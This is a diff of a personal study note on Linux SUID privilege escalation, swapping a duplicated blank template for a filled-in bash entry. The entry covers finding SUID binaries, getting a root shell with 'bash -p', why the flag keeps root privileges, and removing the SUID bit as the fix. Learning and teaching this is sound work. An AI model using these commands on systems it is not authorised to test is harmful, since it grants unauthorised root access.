@@ -1,67 +1,47 @@
-# SUID PrivEsc: [Binary Name]
+# SUID PrivEsc: bash
 
-## 🔍 1. Discovery
+# 1. Discovery
 **Command used to find the SUID bit:**
 ```bash
-find / -perm -4000 -type f 2>/dev/null | grep [binary_name]
+find / -perm -4000 2>/dev/null | grep bash
+```
+
 Expected output:
 
-text
-/usr/bin/[binary_name]
-💥 2. Exploitation
-The exact command to get a root shell:
+```text
+/bin/bash
+```
 
-bash
-[binary_name] [arguments/flags] 
-(Example: find . -exec /bin/sh -p \; -quit)
+# 2. Exploitation
+the exploit command chain:
 
-🧠 3. Why it works (The "Aha!" Moment)
-(Explain the technical flaw here. Why does this command bypass security?)
-
-Does it spawn a shell?
-
-Does it allow reading/writing sensitive files (like /etc/shadow or /etc/passwd)?
-
-Does it allow passing arguments to other binaries?
-
-Example: "The -p flag preserves the elevated privileges (EUID) instead of dropping them, which spawns a root shell."
-
-🛡️ 4. Mitigation (How to fix it)
-*(How would a sysadmin secure this?)_
-
-Remove the SUID bit: chmod u-s /usr/bin/[binary_name]
-
-Or, is this a known CVE that needs patching? (Include CVE number if applicable).# SUID PrivEsc: [Binary Name]
-
-## 🔍 1. Discovery
-**Command used to find the SUID bit:**
 ```bash
-find / -perm -4000 -type f 2>/dev/null | grep [binary_name]
-Expected output:
+bash -p
+```
+command output:
 
-text
-/usr/bin/[binary_name]
-💥 2. Exploitation
-The exact command to get a root shell:
+NO OUTPUT! SHELL SHOULD TURN ROOT:
 
-bash
-[binary_name] [arguments/flags] 
-(Example: find . -exec /bin/sh -p \; -quit)
+```bash
+normalwww-datashell:/$ bash -p      <-- shell change
 
-🧠 3. Why it works (The "Aha!" Moment)
-(Explain the technical flaw here. Why does this command bypass security?)
+rootshell# whoami             <-- shell change
 
-Does it spawn a shell?
+root
 
-Does it allow reading/writing sensitive files (like /etc/shadow or /etc/passwd)?
+rootshell#
+```
 
-Does it allow passing arguments to other binaries?
+# 3. Why it works
+Breaking down the command: bash -p
 
-Example: "The -p flag preserves the elevated privileges (EUID) instead of dropping them, which spawns a root shell."
+bash -> Executes the Bash shell. Because the binary has the SUID bit set, it starts with root privileges (EUID=0).
 
-🛡️ 4. Mitigation (How to fix it)
-*(How would a sysadmin secure this?)_
+-p -> The most important flag. It stands for "privileged mode". By default, Bash will automatically drop its root privileges if it detects that the real user ID (UID) and effective user ID (EUID) do not match (which is exactly what happens with SUID). The -p flag tells Bash: "Do NOT drop the privileges. Keep running as root."
 
-Remove the SUID bit: chmod u-s /usr/bin/[binary_name]
+# 4. Mitigation (How to fix it)
+Remove the SUID bit:
 
-Or, is this a known CVE that needs patching? (Include CVE number if applicable).
+```bash
+chmod u-s /bin/bash
+```
